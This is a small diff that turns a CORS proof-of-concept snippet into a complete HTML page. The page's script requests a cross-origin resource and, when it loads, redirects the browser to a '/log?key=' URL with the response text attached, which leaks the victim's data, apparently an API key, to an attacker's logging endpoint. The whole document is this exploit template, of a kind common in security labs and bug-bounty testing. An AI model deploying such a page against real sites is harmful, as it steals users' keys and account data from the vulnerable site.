@@ -1,3 +1,9 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <title>CORS PoC</title>
+  </head>
+  <body>
 <script>
     var req = new XMLHttpRequest();
     req.onload = reqListener;
@@ -9,9 +15,11 @@
         location = '/log?key=' + this.responseText;
     };
 </script>
-
+  </body>
+</html>
 
 
 <!--
     using when any case not with null
+
 -->
